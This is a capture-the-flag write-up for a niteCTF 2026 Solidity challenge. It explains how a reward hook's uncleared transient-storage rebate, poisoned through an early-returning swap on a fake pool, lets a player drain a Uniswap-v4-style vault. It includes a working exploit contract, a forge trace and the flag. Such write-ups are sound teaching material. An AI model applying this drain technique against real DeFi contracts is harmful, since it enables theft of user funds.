@@ -1,0 +1,175 @@
+---
+title: 'niteCTF 2026 - Hook''s Exchange Service'
+description: 'Poisoning a v4-style hook''s transient rebate slot through an early-returning swap on a fake pool, then cashing it out on the real one'
+date: 2026-12-14
+tags: ['writeup', 'blockchain', 'solidity', 'logic-bug', 'transient-storage', 'nitectf', '2026']
+authors: ['kudaliar']
+draft: false
+---
+
+## Challenge Description
+
+> Captain Hook Started His Exchange Service, that pays you for being loyal
+>
+> Author: fudgesupreme
+
+We get `Setup.sol`, `Vault.sol`, `RewardHook.sol`, `WETH.sol` and `ERC20.sol`, plus an instancer.
+
+## Source Code Analysis
+
+`Setup` creates a single WETH/NITE pool with 100 WETH and 100,000 NITE, a 0.3% fee (`3000`), and a `RewardHook`. The goal is to get the Vault below 1 WETH:
+
+```solidity
+function isSolved() external view returns (bool) {
+    return weth.balanceOf(address(vault)) < 1 ether;
+}
+```
+
+The Vault is a small Uniswap-v4-style design with flash accounting. `unlock()` calls back into the caller. A `swap()` only records per-token **deltas**, and when `unlock` ends every delta must be back to zero:
+
+```solidity
+function unlock(bytes calldata data) external returns (bytes memory) {
+    ...
+    assembly { tstore(LOCK, 1) }
+    bytes memory result = IUnlockCallback(msg.sender).unlockCallback(data);
+    uint256 n;
+    assembly { n := tload(NZ_COUNT) }
+    require(n == 0, "unsettled");
+    ...
+}
+```
+
+The swap calls the pool's hook before and after the math, and adds whatever `afterSwap` returns to the **output** side:
+
+```solidity
+function swap(PoolKey calldata key, bool zeroForOne, int256 amtIn)
+    external locked returns (int256 a0, int256 a1)
+{
+    bytes32 id = toId(key);
+    Pool storage p = pools[id];
+    require(p.initialized);
+
+    if (key.hook != address(0)) {
+        IHook(key.hook).beforeSwap(key, zeroForOne, amtIn);
+    }
+
+    uint256 r0 = p.reserve0;
+    uint256 r1 = p.reserve1;
+    if (r0 == 0 || r1 == 0) {
+        return (0, 0);
+    }
+    ...
+    if (key.hook != address(0)) {
+        int256 outDelta = zeroForOne ? a1 : a0;
+        int256 hd = IHook(key.hook).afterSwap(key, zeroForOne, amtIn, outDelta);
+        if (zeroForOne) a1 -= hd;
+        else a0 -= hd;
+    }
+    _apply(key.token0, msg.sender, -a0);
+    _apply(key.token1, msg.sender, -a1);
+}
+```
+
+This is the "loyalty" hook:
+
+```solidity
+function beforeSwap(PoolKey calldata key, bool, int256 amt) external onlyVault returns (int256) {
+    if (amt > 0) {
+        uint256 rebate = uint256(amt) * key.fee / 1e6 / 2;
+        uint256 cur;
+        assembly { cur := tload(REBATE_SLOT) }
+        if (cur == 0) {
+            assembly { tstore(REBATE_SLOT, rebate) }
+        }
+    }
+    return 0;
+}
+
+function afterSwap(PoolKey calldata key, bool, int256, int256 delta) external onlyVault returns (int256) {
+    ...
+    uint256 rebate;
+    assembly {
+        rebate := tload(REBATE_SLOT)
+        tstore(REBATE_SLOT, 0)
+    }
+    return int256(rebate);
+}
+```
+
+The Vault pays the rebate out of its own token balance.
+
+## The Vulnerability
+
+Three properties combine:
+
+1. **Anyone can create a pool with any `PoolKey`.** `initialize` only checks `token0 < token1` and that the pool is new. We can point a pool at the real `RewardHook` with made-up tokens, zero reserves and any `fee` up to 2²⁴-1. The hook never checks which pool is calling it, so its `onlyVault` check passes.
+2. **`swap` calls `beforeSwap` before checking the reserves.** On a pool with zero reserves it returns `(0, 0)` and never calls `afterSwap`. The rebate written to `REBATE_SLOT` is never cleared. Transient storage lasts for the whole transaction, so the value is still there for the next swap.
+3. **`beforeSwap` only writes when the slot is empty.** The next swap on the *real* pool keeps the poisoned value, and its `afterSwap` returns it as the rebate.
+
+With `fee = 1_000_000` on the fake pool, the rebate is simply `amtIn / 2`. We can set the real pool's next rebate to any amount we like.
+
+## Exploitation
+
+Everything happens inside one `unlockCallback`, and the player needs no tokens:
+
+1. `swap(real, WETH -> NITE, 1e15)`: an ordinary swap. It leaves us owed ~0.997 NITE (enough to cover a 1-wei NITE input later) and owing 0.001 WETH. Its `afterSwap` clears the slot as usual.
+2. `initialize(fake, 0, 0)` with `fake = {0x1000, 0x2000, RewardHook, 1e6}`, then `swap(fake, true, 200e18)`. `beforeSwap` stores `100e18` and the swap returns early.
+3. `swap(real, NITE -> WETH, 1)`: 1 wei in, 0 out, but `afterSwap` returns the poisoned `100e18`, so the Vault records that it owes us 100 WETH.
+4. `take` every positive delta. All deltas end at zero, so `unlock` succeeds.
+
+```solidity
+function unlockCallback(bytes calldata) external returns (bytes memory) {
+    (address t0, address t1, address hook, uint24 fee) = setup.poolKey();
+    PoolKey memory real = PoolKey(t0, t1, hook, fee);
+    address weth = address(setup.weth());
+    address nite = address(setup.nite());
+    bool wethIs0 = t0 == weth;
+
+    vault.swap(real, wethIs0, 1e15);
+
+    uint256 target = ERC20(weth).balanceOf(address(vault));
+    PoolKey memory fake = PoolKey(address(0x1000), address(0x2000), hook, 1_000_000);
+    vault.initialize(fake, 0, 0);
+    vault.swap(fake, true, int256(target * 2));
+
+    vault.swap(real, !wethIs0, 1);
+
+    int256 dw = vault.deltas(weth, address(this));
+    int256 dn = vault.deltas(nite, address(this));
+    if (dw > 0) vault.take(weth, uint256(dw));
+    if (dn > 0) vault.take(nite, uint256(dn));
+    return "";
+}
+```
+
+From the `forge script ... --broadcast -vvvv` trace:
+
+```text
+Vault::swap(fake{fee: 1000000}, true, 200000000000000000000)
+  ├─ RewardHook::beforeSwap(...) ← [Return] 0
+  └─ ← [Return] 0, 0                                  // early return, slot stays poisoned
+Vault::swap(real{fee: 3000}, false, 1)
+  ├─ RewardHook::beforeSwap(...) ← [Return] 0
+  ├─ RewardHook::afterSwap(...) ← [Return] 100000000000000000000 [1e20]
+  └─ ← [Return] -100000000000000000000 [-1e20], 1
+Vault::take(WETH, 99999000000000000000)
+vault WETH left: 0.001 -> isSolved() == true
+```
+
+## A Note on the Infra
+
+This challenge's instancer runs on our old **[TCP1P-CTF-Blockchain-Infra](https://github.com/TCP1P/TCP1P-CTF-Blockchain-Infra)**: the "Blockchain Launcher" page with the redpwn PoW, the Launch / Stop / Flag buttons and the credentials panel.
+
+![TCP1P-CTF-Blockchain-Infra launcher](./tcp1p-blockchain-infra.png)
+
+That infra had several bugs that let players exploit the infra itself instead of the challenge, which would make a challenge like this one pointless. We won't disclose the details here. Since people are still using it, we built a new one that is (hopefully) more secure: **[Chainpit](https://github.com/TCP1P/chainpit)**. You write one challenge, and every player gets a private blockchain, all from a single Docker Compose service.
+
+![Chainpit player view](./chainpit.png)
+
+We'd love to see more people building Web3 challenges and becoming smart contract auditors. We hope Chainpit helps you train, whether you're writing challenges or breaking them.
+
+## Flag
+
+```text
+nite{y0u_s70le_fr0m_c4p741n_h00k_r3sp3ct}
+```
